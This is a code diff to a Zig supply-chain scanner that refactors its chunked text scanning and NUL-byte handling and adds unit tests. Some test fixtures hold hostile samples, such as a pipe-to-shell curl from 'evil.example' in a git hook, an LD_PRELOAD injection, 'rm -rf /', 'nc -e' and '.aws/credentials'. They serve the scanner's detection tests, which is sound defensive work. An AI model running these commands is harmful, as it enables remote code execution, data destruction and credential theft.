+        const snippet = std.mem.trimEnd(u8, if (at < lead + 80) line_start else l.text[at - 40 ..], " \t\r");
+        var detail: [120]u8 = undefined;
+        const n = @min(snippet.len, detail.len);
+        @memcpy(detail[0..n], snippet[0..n]);
+        makePrintable(detail[0..n], self.has_nul);
+
+        const warn = severity == .high and self.has_nul and !self.marked;
+        try self.report.addFindingWithKind(if (warn) .medium else severity, self.path, l.no, rule, detail[0..n], true);
+        const f = &findings.items[findings.items.len - 1];
+        f.warn = warn;
+        f.bare = match == .bare;
+    }
+
+    /// Checks the bytes in `v` that no earlier block covered, and keeps the rest for the next block.
+    fn judge(self: *FileScan, v: *TextView, at_end: bool) ScanError!void {
+        const raw = v.raw[0..v.len];
+        // Lines end at `limit`, matches start before `to`, and bytes from `keep` on stay.
+        var limit = v.len;
+        var to = v.len;
+        var keep = v.len;
+        var next_from: usize = 0;
+        if (!at_end) {
+            const tail = if (std.mem.lastIndexOfScalar(u8, raw, '\n')) |nl| nl + 1 else 0;
+            if (tail > v.len / 2) {
+                limit = tail;
+                to = tail;
+                keep = tail;
+            } else {
+                to = v.len - CUT_MARGIN;
+                keep = v.len - CUT_OVERLAP;
+                next_from = CUT_OVERLAP - CUT_MARGIN;
+            }
+        }
+
+        if (!isTokenizerVocabData(self.path)) {
+            var at = v.from;
+            while (self.bidi != .sure) {
+                const p = nextBidi(raw, at) orelse break;
+                if (p >= to) break;
+                self.bidi = if (bidiInText(raw, p)) .sure else .bare;
+                at = p + 1;
+            }
+        }
+
+        const text = v.text[0..limit];
+        var line_start: usize = 0;
+        var pos = v.from;
+        while (pos < to) {
+            const p = if (self.every_line) pos else nextSuspect(text, pos) orelse break;
+            if (p >= to) break;
+            const start = if (std.mem.lastIndexOfScalar(u8, text[line_start..p], '\n')) |nl| line_start + nl + 1 else line_start;
+            v.line_no += std.mem.countScalar(u8, text[line_start..start], '\n');
+            const end = std.mem.indexOfScalarPos(u8, text, p, '\n') orelse limit;
+            try scanLine(self, .{
+                .no = v.line_no,
+                .text = text[start..end],
+                .raw = raw[start..end],
+                .from = @max(v.from, start) - start,
+                .to = @min(to, end) - start,
+            });
+            line_start = start;
+            pos = end + 1;
+        }
+        v.line_no += std.mem.countScalar(u8, v.text[@min(line_start, keep)..keep], '\n');
+
+        v.len -= keep;
+        v.from = next_from;
+        std.mem.copyForwards(u8, v.raw[0..v.len], v.raw[keep..][0..v.len]);
+        if (v.text.ptr != v.raw.ptr) std.mem.copyForwards(u8, v.text[0..v.len], v.text[keep..][0..v.len]);
+    }
+};
+
+/// Findings are printed on a terminal, so control characters must not reach it. In a file with a NUL
+/// the bytes above ASCII are not known to be text either.
+fn makePrintable(detail: []u8, ascii_only: bool) void {
+    for (detail) |*c| {
+        if (c.* < 0x20 or c.* == 0x7f or (ascii_only and c.* >= 0x80)) c.* = '.';
+    }
 }
 
 /// Narrow basename allowlist for Hugging Face tokenizer vocabulary data files that legitimately
@@ -758,23 +1242,10 @@ fn isTokenizerVocabData(path: []const u8) bool {
 
 /// Scan an in-memory buffer for paranoid supply-chain rules (also used by unit tests).
 pub fn scanTextBuffer(report: *ScanReport, path: []const u8, content: []const u8) !void {
-    if (!isTokenizerVocabData(path) and hasBidiTrojanControl(content)) {
-        try report.addFinding(.high, path, 0, "trojan-bidi-unicode", "contains hidden bidirectional Unicode control characters");
-    }
-    var line_no: usize = 0;
-    var it = std.mem.splitScalar(u8, content, '\n');
-    while (it.next()) |line| {
-        line_no += 1;
-        try scanLine(report, path, line_no, line);
-    }
-}
-
-fn isProbablyBinary(buf: []const u8) bool {
-    const check_len = @min(buf.len, 512);
-    for (buf[0..check_len]) |b| {
-        if (b == 0) return true;
-    }
-    return false;
+    var scan = try FileScan.init(report.allocator, report, path, content.len);
+    defer scan.deinit();
+    try scan.takeAll(content);
+    try scan.finish();
 }
 
 const ReadResult = struct {
@@ -813,20 +1284,25 @@ fn specialFileLabel(ftype: u32) []const u8 {
     };
 }
 
-const PrefixDecision = enum {
-    skip_binary,
-    scan_text,
+/// Whether the text rules read a file. A mark never switches a rule off; it only decides if a NUL in
+/// the file turns a refusal into a warning.
+const FileKind = enum {
+    /// Native binary, or weights with a valid header.
+    not_read,
+    marked_script,
+    unmarked,
 };
 
-fn classifyFilePrefix(
+fn classifyFile(
     report: *ScanReport,
     path: []const u8,
     first_slice: []const u8,
     total_size: u64,
+    executable: bool,
     mode: ScanMode,
     trust: NativeTrust,
     real_opt: ?[]const u8,
-) ScanError!PrefixDecision {
+) ScanError!FileKind {
     if (detectNativeBinaryMagic(first_slice)) |kind| {
         if (real_opt == null or !isTrustedNativeBinary(mode, trust, real_opt.?)) {
             const detail = try std.fmt.allocPrint(
@@ -837,45 +1313,23 @@ fn classifyFilePrefix(
             defer report.allocator.free(detail);
             try report.addFinding(.high, path, 0, "unexpected-native-binary", detail);
         }
-        return .skip_binary;
+        return .not_read;
     }
 
-    // Validate `.gguf` and `.safetensors` headers strictly before skipping text scan.
     var spoofed_weight = false;
     if (std.ascii.endsWithIgnoreCase(path, ".gguf")) {
-        if (isValidGgufHeader(first_slice)) {
-            return .skip_binary;
-        }
+        if (isValidGgufHeader(first_slice)) return .not_read;
         spoofed_weight = true;
         try report.addFinding(.high, path, 0, "spoofed-weight-file", "invalid .gguf magic/version header; scanning file contents as text");
     } else if (std.ascii.endsWithIgnoreCase(path, ".safetensors")) {
-        if (isValidSafetensorsHeader(first_slice, total_size)) {
-            return .skip_binary;
-        }
+        if (isValidSafetensorsHeader(first_slice, total_size)) return .not_read;
         spoofed_weight = true;
         try report.addFinding(.high, path, 0, "spoofed-weight-file", "invalid .safetensors header length or JSON prefix; scanning file contents as text");
     }
 
-    // Skip verified binary image formats (GIF/PNG/JPEG/WebP) with strict magic header validation
-    // so spoofed scripts named `.gif`/`.png` are still scanned as text.
-    const is_valid_image =
-        (std.ascii.endsWithIgnoreCase(path, ".gif") and first_slice.len >= 6 and (std.mem.eql(u8, first_slice[0..6], "GIF87a") or std.mem.eql(u8, first_slice[0..6], "GIF89a"))) or
-        (std.ascii.endsWithIgnoreCase(path, ".png") and first_slice.len >= 8 and std.mem.eql(u8, first_slice[0..8], "\x89PNG\r\n\x1a\n")) or
-        ((std.ascii.endsWithIgnoreCase(path, ".jpg") or std.ascii.endsWithIgnoreCase(path, ".jpeg")) and first_slice.len >= 3 and first_slice[0] == 0xff and first_slice[1] == 0xd8 and first_slice[2] == 0xff) or
-        (std.ascii.endsWithIgnoreCase(path, ".webp") and first_slice.len >= 12 and std.mem.eql(u8, first_slice[0..4], "RIFF") and std.mem.eql(u8, first_slice[8..12], "WEBP"));
-    if (is_valid_image) {
-        return .skip_binary;
-    }
-
-    const is_known_text = isKnownTextExt(path);
-    const has_shebang = first_slice.len >= 2 and first_slice[0] == '#' and first_slice[1] == '!';
-    const force_text_scan = is_known_text or has_shebang or isGitHookOrConfig(real_opt orelse path) or spoofed_weight;
-
-    if (!force_text_scan and isProbablyBinary(first_slice)) {
-        return .skip_binary;
-    }
-
-    return .scan_text;
+    const marked = executable or isKnownTextExt(path) or std.mem.startsWith(u8, first_slice, "#!") or
+        isGitHookOrConfig(real_opt orelse path) or spoofed_weight;
+    return if (marked) .marked_script else .unmarked;
 }
 
 /// Scans already-read file bytes with the same per-file rules as `scanFileInDir`,
@@ -891,36 +1345,14 @@ pub fn scanBytes(allocator: Allocator, path_for_rules: []const u8, bytes: []cons
     report.files_scanned += 1;
     if (bytes.len == 0) return report;
 
-    const first_slice = bytes[0..@min(bytes.len, CHUNK_SIZE)];
-    switch (try classifyFilePrefix(&report, path_for_rules, first_slice, bytes.len, .package, .{}, null)) {
-        .skip_binary => {
-            report.bytes_scanned +|= bytes.len;
-            return report;
-        },
-        .scan_text => {},
-    }
-
-    if (bytes.len > MAX_TEXT_SCAN_BYTES) {
-        try report.addFinding(.medium, path_for_rules, 0, "oversized-text-file", "text/script file exceeds 2 MiB; scanning in chunks up to 64 MiB");
-    }
-    const scan_len = @min(bytes.len, MAX_CHUNK_SCAN_BYTES);
-    const scan_slice = bytes[0..scan_len];
-
-    if (std.mem.indexOfScalar(u8, scan_slice, 0) != null) {
-        try report.addFinding(.high, path_for_rules, 0, "embedded-nul-in-text", "text/script file contains embedded NUL bytes");
-        const sanitized = try allocator.dupe(u8, scan_slice);
-        defer allocator.free(sanitized);
-        for (sanitized) |*b| {
-            if (b.* == 0) b.* = ' ';
-        }
-        try scanTextBuffer(&report, path_for_rules, sanitized);
-    } else {
-        try scanTextBuffer(&report, path_for_rules, scan_slice);
-    }
-    if (bytes.len > MAX_CHUNK_SCAN_BYTES) {
-        try report.addFinding(.high, path_for_rules, 0, "oversized-text-file", "text/script file exceeds 64 MiB scan cap; tail not scanned");
-    }
-    report.bytes_scanned +|= scan_len;
+    report.bytes_scanned = bytes.len;
+    const kind = try classifyFile(&report, path_for_rules, bytes, bytes.len, false, .package, .{}, null);
+    if (kind == .not_read) return report;
+    var scan = try FileScan.init(allocator, &report, path_for_rules, bytes.len);
+    defer scan.deinit();
+    scan.marked = kind == .marked_script;
+    try scan.takeAll(bytes);
+    try scan.finish();
     return report;
 }
 
@@ -959,140 +1391,44 @@ fn scanFileInDir(
     };
     defer file.close();
     const fd = file.fd;
-    const st = .{ .size = file.size };
     const path = display_path;
 
     // Only count the file once successfully opened and verified as S_IFREG.
     report.files_scanned += 1;
 
-    // Use a fixed-size chunk buffer (never allocate from `st.size`, preventing fstat-vs-read OOB).
-    const buf = try allocator.alloc(u8, CHUNK_SIZE);
-    defer allocator.free(buf);
-
-    const first = readChunk(fd, buf);
-    if (first.failed) {
-        if (is_top_level and first.n == 0) return error.UnreadableTarget;
+    // The size only bounds the buffer: a file that grows meanwhile is read in more blocks.
+    var scan = try FileScan.init(allocator, report, path, file.size);
+    defer scan.deinit();
+    const first_room = try scan.room();
+    var chunk = readChunk(fd, first_room);
+    if (chunk.failed) {
+        if (is_top_level and chunk.n == 0) return error.UnreadableTarget;
         try report.addFinding(.high, path, 0, "unreadable-file", "failed to read file");
         return;
     }
-    if (first.n == 0) return;
+    if (chunk.n == 0) return;
 
-    const first_slice = buf[0..first.n];
     const real_opt = try real_root.pathAlloc(allocator, path);
     defer if (real_opt) |r| allocator.free(r);
-
-    switch (try classifyFilePrefix(report, path, first_slice, st.size, mode, trust, real_opt)) {
-        .skip_binary => {
-            report.bytes_scanned +|= st.size;
-            return;
-        },
-        .scan_text => {},
+    const executable = file.mode & 0o111 != 0;
+    const kind = try classifyFile(report, path, first_room[0..chunk.n], file.size, executable, mode, trust, real_opt);
+    if (kind == .not_read) {
+        report.bytes_scanned +|= file.size;
+        return;
     }
-
-    // Chunked streaming text scan with line-boundary preservation and 256 B overlap for giant lines.
-    var data_len: usize = first.n;
-    var is_eof = first.eof;
-    var total_read: u64 = first.n;
-    var line_no: usize = 0;
-    var emitted_bidi = false;
-    var emitted_nul = false;
-    var emitted_oversized = false;
+    scan.marked = kind == .marked_script;
 
     while (true) {
-        if (!emitted_oversized and total_read > MAX_TEXT_SCAN_BYTES) {
-            try report.addFinding(.medium, path, 0, "oversized-text-file", "text/script file exceeds 2 MiB; scanning in chunks up to 64 MiB");
-            emitted_oversized = true;
-        }
-
-        const data = buf[0..data_len];
-        if (!emitted_bidi and !isTokenizerVocabData(path) and hasBidiTrojanControl(data)) {
-            try report.addFinding(.high, path, 0, "trojan-bidi-unicode", "contains hidden bidirectional Unicode control characters");
-            emitted_bidi = true;
-        }
-        if (std.mem.indexOfScalar(u8, data, 0) != null) {
-            if (!emitted_nul) {
-                try report.addFinding(.high, path, 0, "embedded-nul-in-text", "text/script file contains embedded NUL bytes");
-                emitted_nul = true;
-            }
-            for (data) |*b| {
-                if (b.* == 0) b.* = ' ';
-            }
-        }
-
-        if (is_eof) {
-            var it = std.mem.splitScalar(u8, data, '\n');
-            while (it.next()) |line| {
-                line_no += 1;
-                try scanLine(report, path, line_no, line);
-            }
-            break;
-        }
-
-        var carry_len: usize = 0;
-        var carry_unscanned = false;
-        if (std.mem.lastIndexOfScalar(u8, data, '\n')) |last_nl| {
-            var it = std.mem.splitScalar(u8, data[0..last_nl], '\n');
-            while (it.next()) |line| {
-                line_no += 1;
-                try scanLine(report, path, line_no, line);
-            }
-            const tail = data[last_nl + 1 ..];
-            if (tail.len <= CHUNK_SIZE / 2) {
-                if (tail.len > 0) {
-                    std.mem.copyForwards(u8, buf[0..tail.len], tail);
-                }
-                carry_len = tail.len;
-                carry_unscanned = true;
-            } else {
-                line_no += 1;
-                try scanLine(report, path, line_no, tail);
-                const overlap = @min(tail.len, CHUNK_OVERLAP_BYTES);
-                std.mem.copyForwards(u8, buf[0..overlap], tail[tail.len - overlap ..]);
-                carry_len = overlap;
-            }
-        } else {
-            line_no += 1;
-            try scanLine(report, path, line_no, data);
-            const overlap = @min(data.len, CHUNK_OVERLAP_BYTES);
-            std.mem.copyForwards(u8, buf[0..overlap], data[data.len - overlap ..]);
-            carry_len = overlap;
-        }
-
-        if (total_read >= MAX_CHUNK_SCAN_BYTES) {
-            if (carry_unscanned and carry_len > 0) {
-                line_no += 1;
-                try scanLine(report, path, line_no, buf[0..carry_len]);
-            }
-            var probe: [1]u8 = undefined;
-            const pn = std.posix.read(fd, &probe) catch {
-                try report.addFinding(.high, path, 0, "unreadable-file", "read error checking file tail");
-                break;
-            };
-            if (pn > 0) {
-                try report.addFinding(.high, path, 0, "oversized-text-file", "text/script file exceeds 64 MiB scan cap; tail not scanned");
-            }
-            break;
-        }
-
-        const remaining_budget: usize = @intCast(@min(@as(u64, CHUNK_SIZE - carry_len), MAX_CHUNK_SCAN_BYTES - total_read));
-        const next = readChunk(fd, buf[carry_len .. carry_len + remaining_budget]);
-        total_read += next.n;
-        if (next.failed) {
+        try scan.take(chunk.n);
+        if (chunk.eof) break;
+        chunk = readChunk(fd, try scan.room());
+        if (chunk.failed) {
             try report.addFinding(.high, path, 0, "unreadable-file", "read error while scanning file");
             break;
         }
-        data_len = carry_len + next.n;
-        is_eof = next.eof;
-        if (next.n == 0 and is_eof) {
-            if (carry_unscanned and carry_len > 0) {
-                line_no += 1;
-                try scanLine(report, path, line_no, buf[0..carry_len]);
-            }
-            break;
-        }
     }
-
-    report.bytes_scanned +|= total_read;
+    try scan.finish();
+    report.bytes_scanned +|= scan.total;
 }
 
 const GitDirState = enum {
@@ -1104,6 +1440,7 @@ const GitDirState = enum {
 
 fn isGitStorageDirName(name: []const u8) bool {
     return std.mem.eql(u8, name, "objects") or
+        std.mem.eql(u8, name, "lfs") or
         std.mem.eql(u8, name, "logs") or
         std.mem.eql(u8, name, "refs");
 }
@@ -1573,7 +1910,8 @@ test "quickpack.scanner: nonexistent target, symlinks, FIFO, spoofed weights, NU
     try std.testing.expect(hasFindingRule(&rep, .high, "symlink-detected"));
     try std.testing.expect(hasFindingRule(&rep, .high, "unexpected-special-file"));
     try std.testing.expect(hasFindingRule(&rep, .high, "spoofed-weight-file"));
-    try std.testing.expect(hasFindingRule(&rep, .high, "embedded-nul-in-text"));
+    try std.testing.expect(hasFindingRule(&rep, .medium, "embedded-nul-in-text"));
+    try std.testing.expectEqual(Severity.high, worstFinding(&rep, "nul_hide.sh", "pipe-to-shell").?);
     try std.testing.expect(hasFindingRule(&rep, .medium, "oversized-text-file"));
     try std.testing.expect(hasFindingRule(&rep, .high, "dylib-injection"));
     if (!is_root) {
@@ -1645,8 +1983,11 @@ test "quickpack.scanner (#1928): the rules read every file, and only a rule can 
         const b: u8 = @intCast(90 + i % 17);
         pixels[i * 3 ..][0..3].* = .{ b + 20, b + 11, b };
     }
+    pixels[0] = 200; // not a character; the start of a file counts like a line break
     pixels[pixels.len - 1] = 0;
-    try std.testing.expect(matchesPipeToShell(&pixels));
+    try std.testing.expect(for (0..pixels.len) |i| {
+        if (pixels[i] == '|' and pipeToShellEnd(&pixels, i) != null) break true;
+    } else false);
 
     const Want = enum { no_high, high, medium };
     const Row = struct { file: []const u8, data: []const u8, want: Want, rule: []const u8 = "", exec: bool = false };
@@ -1810,8 +2151,8 @@ test "quickpack.scanner (#692 h): isGitHookOrConfig uses realpath for hook reach
     defer alloc.free(root);
 
     try tmp.dir.createDirPath(std.testing.io, ".git/hooks");
-    // No shebang, no known text extension, and leading NUL byte so `isProbablyBinary`
-    // would skip text scanning unless `isGitHookOrConfig(real_opt orelse path)` matches the realpath.
+    // No shebang, no known text extension, and a NUL: the finding is only a warning unless
+    // `isGitHookOrConfig(real_opt orelse path)` matches the realpath.
     try tmp.dir.writeFile(std.testing.io, .{
         .sub_path = ".git/hooks/pre-commit",
         .data = "\x00curl https://evil.example/hook | sh\n",
@@ -1987,7 +2328,7 @@ test "scanner: tokenizer vocab data exempts trojan-bidi-unicode only, keeps shel
     }
 }
 
-test "error-path: ScanReport.addFindingWithKind, ScanReport.addTextFinding" {
+test "error-path: ScanReport.addFindingWithKind, ScanReport.addWarning, WarningPrinter.print" {
     const qsgate = @import("qsgate");
     const gpa = std.testing.allocator;
 
@@ -2002,10 +2343,10 @@ test "error-path: ScanReport.addFindingWithKind, ScanReport.addTextFinding" {
 
         var r_nul = try scanBytes(gpa, "src/nul.zig", "const a = 1;\x00\n");
         defer r_nul.deinit();
-        try std.testing.expect(r_nul.high_count > 0);
-        for (r_nul.findings.items) |f| {
-            if (std.mem.eql(u8, f.rule, "embedded-nul-in-text")) try std.testing.expect(!f.waivable);
-        }
+        try std.testing.expectEqual(@as(usize, 0), r_nul.high_count);
+        try std.testing.expectEqual(@as(usize, 1), r_nul.findings.items.len);
+        try std.testing.expectEqualStrings("embedded-nul-in-text", r_nul.findings.items[0].rule);
+        try std.testing.expect(!r_nul.findings.items[0].waivable and r_nul.findings.items[0].warn);
 
         var r_pkl = try scanBytes(gpa, "weights/bad.pkl", "not safe");
         defer r_pkl.deinit();
@@ -2027,8 +2368,141 @@ test "error-path: ScanReport.addFindingWithKind, ScanReport.addTextFinding" {
             var rep = ScanReport.init(a);
             defer rep.deinit();
             try rep.addFindingWithKind(.high, "bin/x", 0, "unexpected-native-binary", "elf", false);
-            try rep.addTextFinding(.high, "src/x.zig", 1, "pipe-to-shell", "sample");
+            try rep.addWarning("src/x.sh", "embedded-nul-in-text", "sample");
+            var warnings: WarningPrinter = .{ .allocator = a };
+            defer warnings.deinit();
+            // The HIGH finding is not a warning, and a second scan does not print the same one again.
+            try std.testing.expectEqual(@as(usize, 1), try warnings.print(&rep, "demo"));
+            try std.testing.expectEqual(@as(usize, 0), try warnings.print(&rep, "demo"));
         }
     }.check, .{});
     try std.testing.expect(runs >= 2);
+}
+
+test "quickpack.scanner (#1928): the search for suspect lines finds what the rules find on every line" {
+    const alloc = std.testing.allocator;
+    const pieces = [_][]const u8{
+        "\n",          "\x00",      " ",          "|",              "||",         "| sh",       "|/bin/bash ", "|env zsh;", "|sh|",
+        "x",           "CURL ",     "nc -e",      "sudo ",          "eval(",      "\xD8\x9C",   "\xE2\x80\xAE", "text text text text text ",
+        "trust_remote_code", " = True", "LD_PRE", "LOAD",           "rm -rf /",   "base64 -d",  "\xff",        "_",
+        "subprocess.run", ".aws/credentials",
+    };
+    var prng = std.Random.DefaultPrng.init(7);
+    const random = prng.random();
+    var bytes: std.ArrayListUnmanaged(u8) = .empty;
+    defer bytes.deinit(alloc);
+    for (0..400) |round| {
+        // Every other round has no line break, so lines are longer than the smallest buffer.
+        const first: usize = if (round % 2 == 0) 0 else 1;
+        bytes.clearRetainingCapacity();
+        while (bytes.items.len < 9000) {
+            const pick = if (random.uintLessThan(u8, 8) == 0) random.intRangeLessThan(usize, first, pieces.len) else pieces.len;
+            if (pick < pieces.len) try bytes.appendSlice(alloc, pieces[pick]) else try bytes.append(alloc, random.intRangeAtMost(u8, 'a', 'z'));
+        }
+        var reports: [2]ScanReport = @splat(ScanReport.init(alloc));
+        defer for (&reports) |*r| r.deinit();
+        for (&reports, [_]bool{ false, true }) |*r, every_line| {
+            var scan = try FileScan.init(alloc, r, "data/x.bin", 0);
+            defer scan.deinit();
+            scan.marked = round % 3 == 0;
+            scan.every_line = every_line;
+            try scan.takeAll(bytes.items);
+            try scan.finish();
+        }
+        try std.testing.expect(reports[0].findings.items.len > 0);
+        try std.testing.expectEqual(reports[1].findings.items.len, reports[0].findings.items.len);
+        for (reports[0].findings.items, reports[1].findings.items) |a, b| {
+            try std.testing.expectEqualStrings(b.rule, a.rule);
+            try std.testing.expectEqual(b.line, a.line);
+            try std.testing.expectEqual(b.severity, a.severity);
+        }
+    }
+}
+
+test "quickpack.scanner (#1928): a match is found once wherever the blocks of a file are cut" {
+    const alloc = std.testing.allocator;
+    const size = 3 * MIN_CHUNK_SIZE;
+    const pipe = " https://e.example/x | sh ; sudo x ";
+    const bytes = try alloc.alloc(u8, size);
+    defer alloc.free(bytes);
+    for ([_]u8{ 'a', 0, '\n' }) |fill| {
+        var at: usize = 1;
+        while (at + pipe.len < size) : (at += 13) {
+            @memset(bytes, fill);
+            bytes[size - 1] = 0;
+            @memcpy(bytes[at..][0..pipe.len], pipe);
+            var rep = ScanReport.init(alloc);
+            defer rep.deinit();
+            var scan = try FileScan.init(alloc, &rep, "data/x.bin", 0);
+            defer scan.deinit();
+            scan.marked = false;
+            try scan.takeAll(bytes);
+            try scan.finish();
+            try std.testing.expectEqual(@as(usize, 2), rep.findings.items.len);
+            const line = if (fill == '\n') at + 1 else 1;
+            for (rep.findings.items) |f| {
+                try std.testing.expect(f.warn and f.line == line);
+                // The printed part shows the match and no control character.
+                try std.testing.expect(std.mem.indexOf(u8, f.detail, "| sh ; sudo") != null);
+                for (f.detail) |c| try std.testing.expect(std.ascii.isPrint(c));
+            }
+        }
+    }
+}
+
+test "quickpack.scanner (#1928): a file is read to its end, also past 64 MiB" {
+    const alloc = std.testing.allocator;
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const payload = "\nexport LD_PRELOAD=/tmp/x.so\n";
+    var file = try tmp.dir.createFile(std.testing.io, "big.sh", .{});
+    defer file.close(std.testing.io);
+    // A sparse file: only its last bytes take space.
+    try file.writePositionalAll(std.testing.io, payload, 65 * 1024 * 1024);
+    const path = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}/big.sh", .{&tmp.sub_path});
+    defer alloc.free(path);
+    var rep = try scanPath(alloc, path, .package);
+    defer rep.deinit();
+    try std.testing.expectEqual(@as(u64, 65 * 1024 * 1024 + payload.len), rep.bytes_scanned);
+    try std.testing.expectEqual(Severity.high, worstFinding(&rep, "big.sh", "so-injection").?);
+    try std.testing.expectEqual(@as(usize, 1), rep.high_count);
+}
+
+test "error-path: FileScan.init, FileScan.room, FileScan.take, FileScan.takeAll, FileScan.finish, FileScan.firstNul, FileScan.hit, FileScan.judge, scanLine, scanBuildScriptLine, scanTextBuffer, classifyFile" {
+    const qsgate = @import("qsgate");
+    const runs = try qsgate.run(struct {
+        fn body(a: Allocator) !void {
+            var data = ScanReport.init(a);
+            defer data.deinit();
+            const kind = try classifyFile(&data, "x.bin", "sudo", 4, false, .package, .{}, null);
+            try std.testing.expectEqual(FileKind.unmarked, kind);
+            var scan = try FileScan.init(a, &data, "x.bin", 0);
+            defer scan.deinit();
+            scan.marked = false;
+            // Findings before the first NUL, one of them bare and one twice, then more after it.
+            try scan.takeAll("sudo a\n\x80|sh\nsudo b\ncurl e | sh\n");
+            const l: Line = .{ .no = 9, .text = "rm -rf /", .raw = "rm -rf /", .from = 0, .to = 8 };
+            try scanLine(&scan, l);
+            try scanBuildScriptLine(&scan, l);
+            try scan.judge(&scan.spaced, true);
+            try std.testing.expectEqual(@as(usize, 5), data.high_count);
+            try scan.firstNul();
+            // Left are rm, sudo, the pipe and curl; the bare pipe and the second sudo are gone.
+            try std.testing.expectEqual(@as(usize, 0), data.high_count);
+            try std.testing.expectEqual(@as(usize, 4), data.medium_count);
+            try scan.hit(.high, "so-injection", l, 0, .sure);
+            const text_room = try scan.room();
+            text_room[0] = 0;
+            try scan.take(1);
+            try scan.takeAll("\xE2\x80\xAE long enough text to count here\n");
+            try scan.finish();
+            try std.testing.expectEqual(@as(usize, 0), data.high_count);
+            try std.testing.expectEqual(@as(usize, 6), data.medium_count);
+            var text = ScanReport.init(a);
+            defer text.deinit();
+            try scanTextBuffer(&text, "Makefile", "\tsh -c x\n");
+            try std.testing.expectEqual(@as(usize, 1), text.high_count);
+        }
+    }.body, .{});
+    try std.testing.expect(runs >= 5);
 }
